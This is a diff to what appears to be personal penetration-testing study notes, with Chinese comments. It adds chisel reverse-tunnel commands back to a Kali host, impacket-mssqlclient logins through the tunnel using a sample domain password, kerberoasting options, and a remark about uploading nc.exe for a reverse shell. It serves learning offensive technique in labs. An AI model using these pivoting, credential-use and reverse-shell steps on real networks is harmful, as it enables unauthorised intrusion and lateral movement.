@@ -176,7 +176,16 @@ Start-Process .\agent.exe -ArgumentList "-connect 192.168.45.152:11601","-ignore
 │   │   chisel server -p 8088 --reverse
 │   │
 │   ├── Windows - Client
-│   │   .\chisel.exe client 192.168.45.152:8088 R:3306:127.0.0.1:3306         第一个是kali 牺牲的 第二个是kali调用访问  第三个是目标
+│   │   .\chisel.exe client 192.168.45.152:8088 R:1433:127.0.0.1:1433         第一个是kali 牺牲的 第二个是kali调用访问  第三个是目标
+
+以下说pivot 成功后的访问案例
+```
+impacket-mssqlclient HACK/alice.wonderland:'NewPass123!'@127.0.0.1 -windows-auth -port 1433
+impacket-mssqlclient DOMAIN/USER:'PASSWORD'@TUNNEL_HOST -windows-auth -port TUNNEL_PORT
+
+```
+
+
     chmod 777 chisel_linux　
 │   │    chisel_linux client 192.168.45.193:8088 R:3306:127.0.0.1:3306
      chisel_linux client 192.168.45.193:8088 R:3306                                我看到别人的简化版，测试成功
@@ -2289,6 +2298,7 @@ impacket-GetUserSPNs "$DOMAIN/$USER:$PASS" \             ##这个做法不一定
   -request-user winrm_svc
   
  !impacket-mssqlclient               #先链接 后面传nc.exe 拿reverse shell
+
 
 impacket-mssqlclient "$USER:$PASS@$IP"
 impacket-mssqlclient $DOMAIN/"$USER:$PASS@$IP"                 # 不加参数      SQL Server 内部配置的登录账户
